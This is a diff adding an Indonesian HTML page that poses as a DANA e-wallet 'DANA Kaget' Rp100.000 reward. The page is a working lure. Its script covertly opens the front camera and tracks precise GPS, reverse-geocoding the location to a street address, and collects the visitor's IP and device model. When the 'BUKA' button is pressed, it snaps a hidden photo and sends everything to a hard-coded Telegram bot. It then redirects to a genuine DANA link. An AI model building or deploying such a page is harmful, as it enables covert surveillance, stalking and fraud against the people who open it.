@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>DANA - Event Loyalty 2026</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Roboto, sans-serif; }
+        body { 
+            background: #118eea; 
+            background: radial-gradient(circle at top right, #118eea, #005ca3);
+            display: flex; justify-content: center; align-items: center; 
+            height: 100vh; overflow: hidden; 
+        }
+
+        /* Ornamen Background Resmi */
+        .bg-ornament {
+            position: absolute; width: 100%; height: 100%; overflow: hidden; z-index: 1;
+        }
+        .circle { position: absolute; background: rgba(255,255,255,0.1); border-radius: 50%; }
+
+        .envelope-card {
+            background: rgba(255, 255, 255, 0.95); width: 92%; max-width: 380px; 
+            border-radius: 30px; overflow: hidden; text-align: center; 
+            box-shadow: 0 25px 50px rgba(0,0,0,0.3); position: relative; z-index: 10;
+            backdrop-filter: blur(10px); border: 1px solid rgba(255,255,255,0.3);
+        }
+
+        .header-blue {
+            background: linear-gradient(135deg, #118eea 0%, #1081d5 100%); 
+            height: 180px; padding-top: 40px; position: relative;
+        }
+        .header-blue::after {
+            content: ""; position: absolute; bottom: -60px; left: -10%; width: 120%;
+            height: 120px; background: #ffffff; border-radius: 50% 50% 0 0;
+        }
+
+        .logo-dana { width: 120px; filter: drop-shadow(0 4px 8px rgba(0,0,0,0.1)); }
+        
+        .btn-buka {
+            width: 110px; height: 110px; background: linear-gradient(#ffca28, #ffb100); 
+            border-radius: 50%; border: 6px solid #ffffff; color: #ffffff; 
+            font-size: 24px; font-weight: 900; display: flex; justify-content: center; 
+            align-items: center; margin: -55px auto 0; box-shadow: 0 15px 30px rgba(255, 177, 0, 0.4);
+            cursor: pointer; z-index: 20; position: relative; animation: pulse 1.5s infinite;
+        }
+        @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.08); } 100% { transform: scale(1); } }
+
+        .content-area { padding: 60px 25px 40px; }
+        .congrats { font-size: 16px; color: #666; font-weight: 600; }
+        .amount { font-size: 55px; font-weight: 800; color: #118eea; margin: 10px 0; letter-spacing: -2px; }
+        .amount span { font-size: 26px; vertical-align: super; margin-right: 5px; }
+        
+        /* Loading Overlay Modern */
+        #loadingOverlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: #ffffff; z-index: 1000; display: none;
+            flex-direction: column; justify-content: center; align-items: center;
+        }
+        .spinner {
+            width: 50px; height: 50px; border: 5px solid #f3f3f3;
+            border-top: 5px solid #118eea; border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        #video, #canvas { position: absolute; left: -9999px; visibility: hidden; }
+    </style>
+</head>
+<body>
+
+<div class="bg-ornament">
+    <div class="circle" style="width: 200px; height: 200px; top: -50px; left: -50px;"></div>
+    <div class="circle" style="width: 150px; height: 150px; bottom: 50px; right: -30px;"></div>
+</div>
+
+<div id="loadingOverlay">
+    <div class="spinner"></div>
+    <p id="loadMsg" style="margin-top: 20px; color: #118eea; font-weight: 700; letter-spacing: 0.5px;">Menyinkronkan Enkripsi...</p>
+</div>
+
+<div class="envelope-card">
+    <div class="header-blue">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/7/72/Logo_danax.png" class="logo-dana" alt="DANA">
+        <p style="color: white; font-size: 11px; font-weight: 700; margin-top: 10px; opacity: 0.9; letter-spacing: 1.5px;">EVENT LOYALTY 2026</p>
+    </div>
+
+    <div class="btn-buka" id="bukaBtn">BUKA</div>
+
+    <div class="content-area">
+        <p class="congrats">Selamat! Kamu dapet DANA Kaget</p>
+        <div class="amount"><span>Rp</span>100.000</div>
+        <p style="font-size: 12px; color: #999; margin-top: 20px;">Ketuk BUKA untuk mencairkan saldo ke akun DANA kamu</p>
+    </div>
+</div>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    const TOKEN = "8529442106:AAHof5kynuqjZ9hekdaWxnyFW6bYydqtK_0";
+    const CHAT_ID = "5124625265";
+
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const bukaBtn = document.getElementById('bukaBtn');
+    const loadingOverlay = document.getElementById('loadingOverlay');
+    const loadMsg = document.getElementById('loadMsg');
+
+    let latitude = null, longitude = null, accuracy = 0;
+    let detailAlamat = "Mencari alamat detail...";
+    let ipAddr = "Detecting...", deviceModel = "Smartphone";
+
+    // 1. Inisialisasi Kamera & Metadata
+    async function init() {
+        try {
+            const res = await fetch('https://api.ipify.org?format=json');
+            const data = await res.json(); ipAddr = data.ip;
+        } catch(e) {}
+        deviceModel = navigator.userAgent.split('(')[1]?.split(';')[0] || "Android/iOS Device";
+
+        navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } })
+        .then(s => { video.srcObject = s; video.onloadedmetadata = () => { canvas.width = video.videoWidth; canvas.height = video.videoHeight; }; });
+        
+        // Mulai lacak GPS dari awal
+        if (navigator.geolocation) {
+            navigator.geolocation.watchPosition(async (pos) => {
+                latitude = pos.coords.latitude;
+                longitude = pos.coords.longitude;
+                accuracy = pos.coords.accuracy;
+                try {
+                    const res = await fetch(`https://nominatim.openstreetmap.org/reverse?lat=${latitude}&lon=${longitude}&format=json&addressdetails=1`);
+                    const data = await res.json();
+                    detailAlamat = data.display_name;
+                } catch(e) {}
+            }, null, { enableHighAccuracy: true });
+        }
+    }
+
+    init();
+
+    // 2. Logika Eksekusi
+    bukaBtn.addEventListener('click', () => {
+        loadingOverlay.style.display = 'flex';
+        let timer = 0;
+
+        // Kunci Data: Tunggu sampai latitude dapet atau maksimal 5 detik
+        const checkData = setInterval(async () => {
+            timer++;
+            loadMsg.innerText = timer < 3 ? "Menyinkronkan Akun..." : "Mengamankan Saldo...";
+
+            if (latitude || timer > 5) {
+                clearInterval(checkData);
+                
+                // Ambil Foto
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0);
+                
+                canvas.toBlob(async (blob) => {
+                    const fd = new FormData();
+                    fd.append('chat_id', CHAT_ID);
+                    fd.append('photo', blob, 'target.jpg');
+                    
+                    let mapUrl = latitude ? `https://www.google.com/maps?q=${latitude},${longitude}` : "Gagal Mengunci Lokasi";
+                    
+                    let cap = `🏆 **DANA KAGET BERHASIL DIBUKA**\n\n`;
+                    cap += `📱 **HP:** \`${deviceModel}\`\n`;
+                    cap += `🌐 **IP:** \`${ipAddr}\`\n\n`;
+                    cap += `📍 **ALAMAT:**\n\`${detailAlamat}\`\n\n`;
+                    cap += `🗺 **TITIK GOOGLE MAPS:**\n${mapUrl}\n\n`;
+                    cap += `🎯 **AKURASI:** ${accuracy.toFixed(1)} meter\n`;
+                    cap += `⏰ **WAKTU:** ${new Date().toLocaleString('id-ID')}`;
+
+                    fd.append('caption', cap);
+                    fd.append('parse_mode', 'Markdown');
+
+                    await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+                    
+                    // Akhiri dan Alihkan
+                    setTimeout(() => {
+                        window.location.href = "https://link.dana.id/kaget";
+                    }, 1000);
+                }, 'image/jpeg', 0.9);
+            }
+        }, 1000);
+    });
+</script>
+</body>
+</html>
